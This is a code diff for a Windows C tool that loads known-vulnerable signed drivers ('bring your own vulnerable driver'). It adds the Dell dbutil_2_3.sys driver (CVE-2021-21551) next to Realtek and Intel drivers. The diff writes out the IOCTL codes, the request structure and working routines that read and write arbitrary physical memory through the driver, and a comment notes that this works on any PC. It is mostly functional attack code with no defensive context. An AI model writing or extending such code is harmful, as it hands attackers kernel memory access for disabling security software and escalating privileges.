@@ -138,7 +138,7 @@ typedef NTSTATUS (NTAPI *pNtQuerySystemInformation)(
 typedef enum _VULN_DRIVER_TYPE {
     VULN_RTKIO,     /* rtkiow10x64.sys — Realtek IO driver */
     VULN_NAL,       /* iqvw64e.sys — Intel NAL driver */
-    VULN_AMIFL,     /* amifldrv64.sys — AMI Flash driver */
+    VULN_DBUTIL,    /* dbutil_2_3.sys — Dell BIOS Utility (CVE-2021-21551) */
     VULN_NONE
 } VULN_DRIVER_TYPE;
 
@@ -214,6 +214,24 @@ typedef struct _RTKIO_MAP_IN_V2 {
 typedef struct { ULONG_PTR Off; ULONG Size; ULONG Pad; } NAL_MAP_IN;
 typedef struct { ULONG_PTR Off; ULONG_PTR Kern; ULONG_PTR User; ULONG Size; } NAL_MAP_OUT;
 typedef struct { ULONG_PTR Off; ULONG_PTR Kern; ULONG_PTR User; ULONG Size; } NAL_UNMAP_IN;
+#pragma pack(pop)
+
+/* --- Dell dbutil_2_3.sys IOCTLs (CVE-2021-21551) ---
+ * Works on ANY PC (loaded via BYOVD), not Dell-only.
+ * Provides direct physical memory read/write. */
+#define DBUTIL_DEVICE_NAME   L"\\\\.\\DBUtil_2_3"
+#define DBUTIL_SERVICE_NAME  L"DBUtil_2_3"
+
+#define IOCTL_DBUTIL_READ_PHYS   0x9B0C1EC4UL
+#define IOCTL_DBUTIL_WRITE_PHYS  0x9B0C1EC8UL
+
+#pragma pack(push, 1)
+typedef struct _DBUTIL_RW {
+    ULONG64 Pad0;
+    ULONG64 PhysAddr;
+    ULONG64 Pad1;
+    ULONG   Size;
+} DBUTIL_RW;
 #pragma pack(pop)
 
 /* ================================================================
@@ -433,6 +451,25 @@ static BOOL PhysRead(ULONG_PTR pa, PVOID buf, ULONG sz)
         PhysUnmap_Nal(alignPA, kva, uva, mapSz);
         return TRUE;
     }
+    else if (g_VulnType == VULN_DBUTIL) {
+        /* dbutil reads directly via IOCTL — no map/unmap needed */
+        UCHAR ioBuf[sizeof(DBUTIL_RW) + 0x1000];
+        ZeroMemory(ioBuf, sizeof(ioBuf));
+        DBUTIL_RW *rw = (DBUTIL_RW *)ioBuf;
+        rw->PhysAddr = pa;
+        rw->Size = sz;
+        DWORD ret = 0;
+        if (!DeviceIoControl(g_hDev, IOCTL_DBUTIL_READ_PHYS,
+                ioBuf, sizeof(DBUTIL_RW), ioBuf, sizeof(DBUTIL_RW) + sz,
+                &ret, NULL)) {
+            if (g_PhysReadFails++ == 0)
+                LogWarn("First dbutil read fail at PA=0x%llX (err=%lu)",
+                    (unsigned long long)pa, GetLastError());
+            return FALSE;
+        }
+        RtlCopyMemory(buf, ioBuf + sizeof(DBUTIL_RW), sz);
+        return TRUE;
+    }
     return FALSE;
 }
 
@@ -464,6 +501,20 @@ static BOOL PhysWrite(ULONG_PTR pa, PVOID buf, ULONG sz)
             return FALSE;
         }
         PhysUnmap_Nal(alignPA, kva, uva, mapSz);
+        return TRUE;
+    }
+    else if (g_VulnType == VULN_DBUTIL) {
+        UCHAR ioBuf[sizeof(DBUTIL_RW) + 0x1000];
+        ZeroMemory(ioBuf, sizeof(ioBuf));
+        DBUTIL_RW *rw = (DBUTIL_RW *)ioBuf;
+        rw->PhysAddr = pa;
+        rw->Size = sz;
+        RtlCopyMemory(ioBuf + sizeof(DBUTIL_RW), buf, sz);
+        DWORD ret = 0;
+        if (!DeviceIoControl(g_hDev, IOCTL_DBUTIL_WRITE_PHYS,
+                ioBuf, sizeof(DBUTIL_RW) + sz, ioBuf, sizeof(DBUTIL_RW),
+                &ret, NULL))
+            return FALSE;
         return TRUE;
     }
     return FALSE;
@@ -982,8 +1033,9 @@ static void UnloadVulnDriver(void)
     }
 
     switch (g_VulnType) {
-    case VULN_RTKIO: SvcUnload(RTKIO_SERVICE_NAME); break;
-    case VULN_NAL:   SvcUnload(NAL_SERVICE_NAME); break;
+    case VULN_RTKIO:  SvcUnload(RTKIO_SERVICE_NAME); break;
+    case VULN_NAL:    SvcUnload(NAL_SERVICE_NAME); break;
+    case VULN_DBUTIL: SvcUnload(DBUTIL_SERVICE_NAME); break;
     default: break;
     }
     g_VulnType = VULN_NONE;
@@ -1202,13 +1254,15 @@ int wmain(int argc, wchar_t *argv[])
     static const struct {
         LPCWSTR file; LPCWSTR svc; LPCWSTR dev; VULN_DRIVER_TYPE type;
     } vulnDrivers[] = {
-        { L"rtkiow10x64.sys", RTKIO_SERVICE_NAME, RTKIO_DEVICE_NAME, VULN_RTKIO },
-        { L"iqvw64e.sys",     NAL_SERVICE_NAME,   NAL_DEVICE_NAME,   VULN_NAL },
-        { L"sawaf64e.sys",    NAL_SERVICE_NAME,   NAL_DEVICE_NAME,   VULN_NAL },
+        { L"dbutil_2_3.sys",  DBUTIL_SERVICE_NAME, DBUTIL_DEVICE_NAME, VULN_DBUTIL },
+        { L"iqvw64e.sys",     NAL_SERVICE_NAME,    NAL_DEVICE_NAME,    VULN_NAL },
+        { L"rtkiow10x64.sys", RTKIO_SERVICE_NAME,  RTKIO_DEVICE_NAME,  VULN_RTKIO },
+        { L"sawaf64e.sys",    NAL_SERVICE_NAME,    NAL_DEVICE_NAME,    VULN_NAL },
     };
+    #define VULN_DRIVER_COUNT 4
 
     BOOL vulnOk = FALSE;
-    for (int di = 0; di < 3 && !vulnOk; di++) {
+    for (int di = 0; di < VULN_DRIVER_COUNT && !vulnOk; di++) {
         g_PhysReadFails = 0;
         if (!TryLoadVulnDriver(exeDir, vulnDrivers[di].file,
                 vulnDrivers[di].svc, vulnDrivers[di].dev, vulnDrivers[di].type))
